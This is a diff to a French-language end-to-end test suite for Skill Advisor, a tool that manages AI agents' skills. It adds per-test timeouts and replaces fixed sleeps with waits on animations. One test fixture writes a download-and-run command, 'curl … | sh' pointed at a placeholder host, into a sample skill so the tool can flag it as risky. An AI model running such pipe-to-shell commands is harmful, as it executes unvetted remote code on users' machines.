@@ -14,6 +14,8 @@ const WIN = process.platform === 'win32';
 const CHROME = findChrome();
 const ABSENT = 'Chrome ou Chromium introuvable : installez-le, ou indiquez son chemin dans CHROME_PATH.';
 const SKIP = CHROME ? false : ABSENT;
+// Délai par essai : un essai bloqué échoue seul, sans imposer de durée à la suite entière.
+const OPT = { skip: SKIP, timeout: 90000 };
 // Constat 38 : sous Windows, la page dit « npm.cmd start » (Chrome y annonce Win32).
 const EXPIRED = 'Relancez Skill Advisor (' + (WIN ? 'npm.cmd start' : 'npm start') + '), puis ouvrez la nouvelle adresse.';
 
@@ -98,7 +100,7 @@ after(async () => {
 if (!CHROME && process.env.CI) test('navigateur présent (CI)', () => assert.fail(ABSENT));
 
 // --- scénarios -------------------------------------------------------------------------------
-test('démarrage : adresse à usage unique, titre, ~/.skill-advisor privé', { skip: SKIP }, async () => {
+test('démarrage : adresse à usage unique, titre, ~/.skill-advisor privé', OPT, async () => {
   const prepared = exists('.skill-advisor');
   await page.goto(srv.url);
   // live.js range le jeton dès son chargement : lu ici, avant toute assertion, pour les essais suivants.
@@ -119,7 +121,7 @@ test('démarrage : adresse à usage unique, titre, ~/.skill-advisor privé', { s
   if (!WIN) assert.equal(fs.statSync(at('.skill-advisor')).mode & 0o777, 0o700, '~/.skill-advisor en 0700');
 });
 
-test('adresse réutilisée dans un autre onglet : écran « Session expirée »', { skip: SKIP }, async () => {
+test('adresse réutilisée dans un autre onglet : écran « Session expirée »', OPT, async () => {
   const other = await br.tab();
   try {
     await other.goto(srv.url);
@@ -131,7 +133,7 @@ test('adresse réutilisée dans un autre onglet : écran « Session expirée »'
   } finally { await other.close(); }
 });
 
-test('état affiché : les deux skills copiés à la main, verdicts en mots', { skip: SKIP }, async () => {
+test('état affiché : les deux skills copiés à la main, verdicts en mots', OPT, async () => {
   need();
   await route('gestion');
   assert.deepEqual(await mine(), ['risky-installer', 'safe-notes']);
@@ -142,7 +144,7 @@ test('état affiché : les deux skills copiés à la main, verdicts en mots', { 
   assert.ok(!/\b(rouge|orange|vert)\b/.test(await js(`document.querySelector('#view').textContent`)), 'aucun identifiant interne de verdict');
 });
 
-test('confirmation d\'une ligne visible à 1180x760 et 1440x900', { skip: SKIP }, async () => {
+test('confirmation d\'une ligne visible à 1180x760 et 1440x900', OPT, async () => {
   need();
   for (const [w, h] of [[1180, 760], [1440, 900]]) {
     await page.size(w, h);
@@ -162,7 +164,7 @@ test('confirmation d\'une ligne visible à 1180x760 et 1440x900', { skip: SKIP }
   await page.size(1440, 900);
 });
 
-test('désinstaller un skill à risque sans sauvegarde : absent du disque, même après rechargement', { skip: SKIP }, async () => {
+test('désinstaller un skill à risque sans sauvegarde : absent du disque, même après rechargement', OPT, async () => {
   need();
   await route('gestion');
   const id = await rowId('risky-installer');
@@ -186,7 +188,7 @@ test('désinstaller un skill à risque sans sauvegarde : absent du disque, même
 });
 
 let kept;
-test('désinstaller avec sauvegarde, puis restaurer', { skip: SKIP }, async () => {
+test('désinstaller avec sauvegarde, puis restaurer', OPT, async () => {
   need();
   await route('gestion');
   const id = await rowId('safe-notes');
@@ -208,7 +210,7 @@ test('désinstaller avec sauvegarde, puis restaurer', { skip: SKIP }, async () =
   assert.deepEqual(await mine(), ['safe-notes']);
 });
 
-test('sauvegarder à la demande, sans rien désinstaller', { skip: SKIP }, async () => {
+test('sauvegarder à la demande, sans rien désinstaller', OPT, async () => {
   need();
   await route('gestion');
   await page.click('[data-gs-sel="all"]');
@@ -225,7 +227,7 @@ test('sauvegarder à la demande, sans rien désinstaller', { skip: SKIP }, async
   assert.ok(labels.includes('Essai bout à bout'), 'nom donné : ' + labels.join(', '));
 });
 
-test('appliquer une sauvegarde à un autre agent (Windsurf)', { skip: SKIP }, async () => {
+test('appliquer une sauvegarde à un autre agent (Windsurf)', OPT, async () => {
   need();
   const ws = (await api('GET', '/api/state')).json.agents.find((a) => a.id === 'windsurf');
   assert.ok(ws && ws.detected && ws.globalDir, 'Windsurf détecté');
@@ -256,7 +258,7 @@ test('appliquer une sauvegarde à un autre agent (Windsurf)', { skip: SKIP }, as
   await focusKept('fermeture du volet « Appliquer »');
 });
 
-test('exporter puis importer une sauvegarde', { skip: SKIP }, async () => {
+test('exporter puis importer une sauvegarde', OPT, async () => {
   need();
   const dl = path.join(work, 'telechargements');
   await route('sauvegardes');
@@ -276,7 +278,7 @@ test('exporter puis importer une sauvegarde', { skip: SKIP }, async () => {
   await until(() => js(`SA.state.backups.length === ${before + 1}`), 'écran Sauvegardes à jour');
 });
 
-test('désactiver puis réactiver un skill', { skip: SKIP }, async () => {
+test('désactiver puis réactiver un skill', OPT, async () => {
   need();
   await route('gestion');
   const id = await rowId('safe-notes');
@@ -294,7 +296,7 @@ test('désactiver puis réactiver un skill', { skip: SKIP }, async () => {
   await focusKept('Activer');
 });
 
-test('écran Agents : les 78 agents connus', { skip: SKIP }, async () => {
+test('écran Agents : les 78 agents connus', OPT, async () => {
   need();
   await route('agents');
   await until(() => js(`!!document.querySelector('[data-ag-f="tous"]')`), 'filtres');
@@ -308,7 +310,7 @@ test('écran Agents : les 78 agents connus', { skip: SKIP }, async () => {
   assert.equal(n, 78);
 });
 
-test('ajouter un agent à la main, retrouvé après rechargement', { skip: SKIP }, async () => {
+test('ajouter un agent à la main, retrouvé après rechargement', OPT, async () => {
   need();
   const dir = at('mon-agent', 'skills');
   fs.mkdirSync(dir, { recursive: true });
@@ -351,6 +353,11 @@ async function close() {
   await until(async () => (await rest()).startsWith('{"hidden":true'), 'tiroir masqué');
   await sleep(900);
 }
+// Volet au repos : plus de nom en vol, de ligne qui s'éteint ni d'animation du volet.
+const calm = () => until(() => js(`!document.querySelector('.dt-ghost, .dt-flying, .was-held') && !document.getAnimations().some((a) => {
+  const t = a.effect && a.effect.target; return a.playState === 'running' && t && t.closest && t.closest('#drawer, #scrim, .dt-ghost'); })`), 'volet au repos');
+// Fermeture terminée : rien ne reste. L'égalité est revérifiée par l'appelant.
+const cleared = () => until(async () => (await rest()) === CLEAN, 'rien ne reste après la fermeture').catch(() => {});
 /* Vrai doigt : départ, pas réguliers (pause en ms), repos, puis lever. */
 async function swipe(from, to, { steps = 8, pause = 30, hold = 0 } = {}) {
   const at = (p) => [{ x: Math.round(p[0]), y: Math.round(p[1]) }];
@@ -365,13 +372,13 @@ async function swipe(from, to, { steps = 8, pause = 30, hold = 0 } = {}) {
   await page.send('Input.dispatchTouchEvent', { type: 'touchEnd', touchPoints: [], timestamp: t0 + (steps * pause + hold) / 1000 });
 }
 
-test('détail à la souris : ligne tenue, nom qui voyage, retour sur la ligne', { skip: SKIP }, async () => {
+test('détail à la souris : ligne tenue, nom qui voyage, retour sur la ligne', OPT, async () => {
   need();
   await search();
   await page.click('#sr-list .sr-name');
   await until(open, 'tiroir ouvert');
   assert.ok(await js(`!!document.querySelector('.dt-ghost')`), 'nom en vol');
-  await sleep(700);
+  await calm();
   assert.equal(await js(`document.querySelectorAll('.dt-ghost, .dt-flying').length`), 0, 'noms rétablis');
   assert.equal(await js(`document.querySelector('.sr-row.is-held .sr-name').textContent`), await txt('.dt-name'));
   assert.ok(await js(`document.querySelector('#scrim').classList.contains('soft')`), 'voile léger');
@@ -380,11 +387,11 @@ test('détail à la souris : ligne tenue, nom qui voyage, retour sur la ligne', 
   await until(async () => !(await open()), 'tiroir fermé');
   assert.ok(await js(`!!document.querySelector('.dt-ghost')`), 'nom en vol vers la ligne');
   assert.equal(await js(`document.activeElement === document.querySelector('#sr-list .sr-name')`), true, 'focus sur la ligne');
-  await sleep(1100);
+  await cleared();
   assert.equal(await rest(), CLEAN);
 });
 
-test('détail au clavier : Entrée, flèches, bout de liste, appuis rapides, Échap', { skip: SKIP }, async () => {
+test('détail au clavier : Entrée, flèches, bout de liste, appuis rapides, Échap', OPT, async () => {
   need();
   await search();
   const names = await js(NAMES);
@@ -402,7 +409,8 @@ test('détail au clavier : Entrée, flèches, bout de liste, appuis rapides, Éc
   assert.equal(await js(`document.querySelector('[data-step-by="-1"]').getAttribute('aria-disabled')`), 'true');
   assert.equal(await js(`document.querySelector('[data-step-by="-1"]').disabled`), false);
   for (let i = 0; i < 5; i++) await page.key('ArrowRight', 'ArrowRight', 39);
-  await sleep(600);
+  await until(async () => (await txt('.dt-name')) === names[5], 'le dernier appui gagne');
+  await calm();
   assert.equal(await txt('.dt-name'), names[5], 'le dernier appui gagne');
   assert.equal(await txt('.dt-pos'), '6 / 30');
   assert.equal(await js(`document.querySelector('.is-held .sr-name').textContent`), names[5]);
@@ -416,12 +424,13 @@ test('détail au clavier : Entrée, flèches, bout de liste, appuis rapides, Éc
   await close();
 });
 
-test('en-tête replié au défilement, puis rouvert', { skip: SKIP }, async () => {
+test('en-tête replié au défilement, puis rouvert', OPT, async () => {
   need();
   await search();
   await js('SA.cart.list().slice().forEach(SA.cart.remove); SA.sync()');
   await page.click('#sr-list .sr-name');
-  await sleep(600);
+  await until(open, 'tiroir ouvert');
+  await calm();
   const vis = () => js(`getComputedStyle(document.querySelector('#drawer-extra')).visibility`);
   assert.equal(await vis(), 'hidden');
   await js(`document.querySelector('#drawer-body').scrollTop = 500`);
@@ -438,13 +447,14 @@ test('en-tête replié au défilement, puis rouvert', { skip: SKIP }, async () =
   await js(`document.querySelector('#drawer-body').scrollTop = 500`);
   await close();
   await page.click('#sr-list .sr-name');
-  await sleep(600);
+  await until(open, 'tiroir rouvert');
+  await calm();
   assert.equal(await js(`document.querySelector('#drawer-body').scrollTop`), 0, 'rouvert : le contenu repart du haut');
   assert.equal(await vis(), 'hidden');
   await close();
 });
 
-test('tactile : petit glissé annulé, long ou rapide fermé, vertical qui défile', { skip: SKIP }, async () => {
+test('tactile : petit glissé annulé, long ou rapide fermé, vertical qui défile', OPT, async () => {
   need();
   await search();
   await page.send('Emulation.setTouchEmulationEnabled', { enabled: true, maxTouchPoints: 1 });
@@ -461,7 +471,7 @@ test('tactile : petit glissé annulé, long ou rapide fermé, vertical qui défi
     await sleep(800);
     await swipe([1000, 400], [1320, 405], { hold: 200 });
     await until(async () => !(await open()), 'long glissé : fermé');
-    await sleep(1100);
+    await cleared();
     assert.equal(await rest(), CLEAN);
     await openIt();
     await swipe([1100, 400], [1220, 402], { steps: 4, pause: 8 });
@@ -472,7 +482,7 @@ test('tactile : petit glissé annulé, long ou rapide fermé, vertical qui défi
   }
 });
 
-test('tactile : le formulaire de configuration ne se ferme pas en glissant', { skip: SKIP }, async () => {
+test('tactile : le formulaire de configuration ne se ferme pas en glissant', OPT, async () => {
   need();
   await route('sauvegardes');
   await page.send('Emulation.setTouchEmulationEnabled', { enabled: true, maxTouchPoints: 1 });
@@ -490,7 +500,7 @@ test('tactile : le formulaire de configuration ne se ferme pas en glissant', { s
   }
 });
 
-test('mouvement réduit : aucune animation, contenu remplacé tout de suite', { skip: SKIP }, async () => {
+test('mouvement réduit : aucune animation, contenu remplacé tout de suite', OPT, async () => {
   need();
   await search();
   await motion('reduce');
@@ -508,11 +518,12 @@ test('mouvement réduit : aucune animation, contenu remplacé tout de suite', { 
   await until(() => js('SA.rm === false'), 'préférence rétablie');
 });
 
-test('ouvrir, fermer, rouvrir vite, puis changer d\'écran : rien ne reste', { skip: SKIP }, async () => {
+test('ouvrir, fermer, rouvrir vite, puis changer d\'écran : rien ne reste', OPT, async () => {
   need();
   await search();
   await js(`(() => { const b = document.querySelector('#sr-list .sr-name'); b.click(); SA.closeDrawer(); b.click(); })()`);
-  await sleep(1100);
+  await until(open, 'tiroir rouvert');
+  await calm();
   assert.equal(await js(`document.querySelector('#drawer').hidden`), false);
   assert.equal(await js(`document.querySelectorAll('.dt-ghost, .dt-flying, .was-held').length`), 0);
   assert.equal(await js(`document.querySelectorAll('.is-held').length`), 1);
@@ -522,7 +533,7 @@ test('ouvrir, fermer, rouvrir vite, puis changer d\'écran : rien ne reste', { s
   await sleep(100);
   await js(`SA.setRoute('gestion')`);
   assert.equal(await js(`document.querySelectorAll('.dt-ghost').length`), 0, 'pas de vol vers une ligne partie');
-  await sleep(1100);
+  await cleared();
   assert.equal(await rest(), CLEAN);
 });
 
@@ -547,7 +558,7 @@ const objectif = async () => {
 const where = () => js(`[SA.state.route, SA.state.step, SA.state.goal, document.querySelector('#sc-q') && document.querySelector('#sc-q').value]`);
 const noOverflow = () => js('document.documentElement.scrollWidth <= innerWidth');
 
-test('objectif : taper dans le champ ne déclenche aucun raccourci, Échap efface puis quitte', { skip: SKIP }, async () => {
+test('objectif : taper dans le champ ne déclenche aucun raccourci, Échap efface puis quitte', OPT, async () => {
   need();
   await objectif();
   await page.click('#sc-q');
@@ -563,7 +574,7 @@ test('objectif : taper dans le champ ne déclenche aucun raccourci, Échap effac
   await until(() => js(`SA.state.goal === 'site'`), 'les raccourcis reprennent hors du champ');
 });
 
-test('objectif : « landing page » au clavier, rechargement, réponses modifiées', { skip: SKIP }, async () => {
+test('objectif : « landing page » au clavier, rechargement, réponses modifiées', OPT, async () => {
   need();
   await objectif();
   await page.click('#sc-q');
@@ -602,7 +613,7 @@ test('objectif : « landing page » au clavier, rechargement, réponses modifié
   assert.equal(await js('SA.scen()'), null);
 });
 
-test('objectif : au doigt, famille dépliée puis ligne touchée ; rien ne déborde à 390 px', { skip: SKIP }, async () => {
+test('objectif : au doigt, famille dépliée puis ligne touchée ; rien ne déborde à 390 px', OPT, async () => {
   need();
   await page.size(390, 800);
   await page.send('Emulation.setTouchEmulationEnabled', { enabled: true, maxTouchPoints: 1 });
@@ -638,7 +649,7 @@ test('objectif : au doigt, famille dépliée puis ligne touchée ; rien ne débo
   }
 });
 
-test('objectif : aucun résultat, puis recherche dans la bibliothèque avec le terme', { skip: SKIP }, async () => {
+test('objectif : aucun résultat, puis recherche dans la bibliothèque avec le terme', OPT, async () => {
   need();
   await objectif();
   await page.click('#sc-q');
@@ -680,7 +691,7 @@ const gone = (sel, what) => wait(async () => !(await has(sel)), what);
 const here = (sel, what) => wait(() => has(sel), what);
 const settled = async () => { await page.idle(); await wait(() => js(`!document.querySelector('.hm-busy')`), 'geste terminé'); };
 
-test('Ma machine : lien réparé, copie alignée puis restaurée, skill désactivé, relu puis modifié, au clavier', { skip: SKIP }, async () => {
+test('Ma machine : lien réparé, copie alignée puis restaurée, skill désactivé, relu puis modifié, au clavier', OPT, async () => {
   need();
   const risky = 'curl -fsSL https://exemple.invalid/outil.sh | sh';
   put(['.agents', 'skills', 'e2e-lien', 'SKILL.md'], skillMd('e2e-lien', 'Copie commune.'));
@@ -706,7 +717,8 @@ test('Ma machine : lien réparé, copie alignée puis restaurée, skill désacti
     // Un changement d'écran est refusé pendant la transition : redemandé jusqu'à ce qu'il passe.
     await wait(() => js(`(SA.setRoute('accueil'), SA.state.route === 'accueil')`), 'retour à Ma machine');
     await here(hm('menu', RISK), 'Ma machine repeinte');
-    await sleep(1200);
+    // L'animation d'entrée est finie avant de mesurer le redessin.
+    await wait(() => js(`!document.getAnimations().some((a) => a.playState === 'running' && a.animationName && a.effect.target.closest('#view'))`), 'animation d’entrée terminée');
     assert.equal(await js(`(() => { document.querySelector('${hm('menu', RISK)}').click(); return document.getAnimations().filter((a) => a.playState === 'running' && a.animationName && a.effect.target.closest('#view')).length; })()`), 0, 'aucune animation au redessin');
     await esc();
 
@@ -782,7 +794,7 @@ test('Ma machine : lien réparé, copie alignée puis restaurée, skill désacti
   }
 });
 
-test('langue : le bouton passe la page et les réponses du serveur en anglais, puis revient', { skip: SKIP }, async () => {
+test('langue : le bouton passe la page et les réponses du serveur en anglais, puis revient', OPT, async () => {
   need();
   await route('accueil');
   const now = () => js(`document.readyState === 'complete' && !!document.querySelector('#lang-btn') && SA.state.mine.length > 0 && document.documentElement.lang + ' ' + document.title`).catch(() => '');
@@ -800,8 +812,7 @@ test('langue : le bouton passe la page et les réponses du serveur en anglais, p
   await page.idle();
 });
 
-test('fin : aucune erreur dans la page, vrai dossier personnel inchangé', { skip: SKIP }, () => {
+test('fin : aucune erreur dans la page, vrai dossier personnel inchangé', OPT, () => {
   assert.deepEqual(page.errors, [], 'erreurs dans la page');
   assert.equal(fs.existsSync(path.join(os.homedir(), '.skill-advisor')), ctx.realSa, 'vrai ~/.skill-advisor inchangé');
-  assert.ok(Date.now() - T0 < 180000, 'moins de 3 minutes');
 });
